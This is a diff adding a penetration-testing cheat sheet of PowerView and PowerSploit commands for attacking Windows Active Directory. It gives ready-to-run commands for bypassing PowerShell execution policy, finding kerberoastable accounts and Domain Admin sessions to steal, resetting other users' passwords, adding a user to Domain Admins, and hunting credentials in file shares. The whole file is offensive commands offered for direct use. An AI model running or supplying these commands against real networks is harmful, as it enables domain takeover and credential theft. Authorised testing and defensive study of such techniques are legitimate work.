@@ -1,0 +1,66 @@
+% powerview, powersploit
+@ vars-common
+
+; Runs ON a Windows target in PowerShell. Transfer PowerView.ps1
+; (github.com/PowerShellMafia/PowerSploit -> Recon, or the dev branch).
+; Linux equivalents: nxc ldap / ldapsearch / bloodhound-python (see those sheets).
+
+; ---- Load (bypass execution policy, import) ----
+powershell -ep bypass
+. .\PowerView.ps1
+
+; ---- Domain / user / computer recon ----
+
+# current domain + domain controllers
+Get-Domain; Get-DomainController
+
+# all users (add -Properties *, or filter)
+Get-DomainUser -Properties samaccountname,description | fl
+
+# users with SPNs (kerberoastable) / without preauth (asrep)
+Get-DomainUser -SPN; Get-DomainUser -PreauthNotRequired
+
+# all computers / servers / DCs
+Get-DomainComputer -Properties dnshostname,operatingsystem
+
+# group members (recursive)
+Get-DomainGroupMember 'Domain Admins' -Recurse
+
+; ---- Access / sessions / local admin ----
+
+# where does my current user have local admin?
+Find-LocalAdminAccess
+
+# sessions on a host (hunt for admins to steal)
+Get-NetSession -ComputerName <host>
+
+# find where Domain Admins are logged in
+Find-DomainUserLocation -UserGroupIdentity 'Domain Admins'
+
+; ---- ACLs / delegation / trusts ----
+
+# interesting ACLs (who can control what)
+Find-InterestingDomainAcl -ResolveGUIDs
+
+# ACLs on a specific object
+Get-DomainObjectAcl -Identity '<user>' -ResolveGUIDs | ? { $_.ActiveDirectoryRights -match 'WriteDacl|GenericAll|WriteOwner' }
+
+# domain trusts (and map across them)
+Get-DomainTrust; Get-DomainTrustMapping
+
+; ---- Write actions (abuse ACLs) ----
+
+# set an SPN for targeted kerberoast
+Set-DomainObject -Identity '<user>' -Set @{serviceprincipalname='nonexistent/BLAH'}
+
+# reset a user's password (ForceChangePassword)
+Set-DomainUserPassword -Identity '<user>' -AccountPassword (ConvertTo-SecureString '<new_password>' -AsPlainText -Force)
+
+# add member to a group (GenericAll on group)
+Add-DomainGroupMember -Identity 'Domain Admins' -Members '<user>'
+
+; ---- Companion GhostPack / PowerSploit tools (transfer separately) ----
+; PowerUp.ps1  -> Invoke-AllChecks            (service/privesc misconfigs)
+; SharpUp.exe  -> SharpUp.exe audit
+; Seatbelt.exe -> Seatbelt.exe -group=all     (host triage)
+; Snaffler.exe -> Snaffler.exe -s -o out.txt  (hunt creds in shares)
